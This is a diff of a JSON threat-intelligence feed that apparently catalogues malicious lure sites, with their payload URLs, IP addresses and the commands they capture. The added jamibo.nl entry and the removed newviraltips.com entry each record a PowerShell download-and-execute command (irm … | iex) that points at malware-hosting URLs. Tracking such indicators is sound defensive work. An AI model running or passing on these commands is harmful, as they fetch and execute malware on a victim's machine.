@@ -1,5 +1,27 @@
 [
   {
+    "UrlDomain": "jamibo.nl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "193.141.3.67"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxhyy3vy028j0oml8y0tif1l",
+    "ScannedAt": "2026-12-10T19:47:30.098000+00:00"
+  },
+  {
     "UrlDomain": "deliverysantaelena.com",
     "DeliveryUrl": [
       "fastly.jsdelivr.net"
@@ -6358,32 +6380,5 @@
     ],
     "ReportId": "cmxgk5yf900090omlg9xs2yq4",
     "ScannedAt": "2026-12-09T20:05:55.628000+00:00"
-  },
-  {
-    "UrlDomain": "newviraltips.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "IP": [
-      "172.67.162.143"
-    ],
-    "Related": [
-      {
-        "Value": "ehoieaeetoold.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "ReportId": "cmxgj1w3o071r0omlfclbphpf",
-    "ScannedAt": "2026-12-09T19:34:46.727000+00:00"
   }
 ]
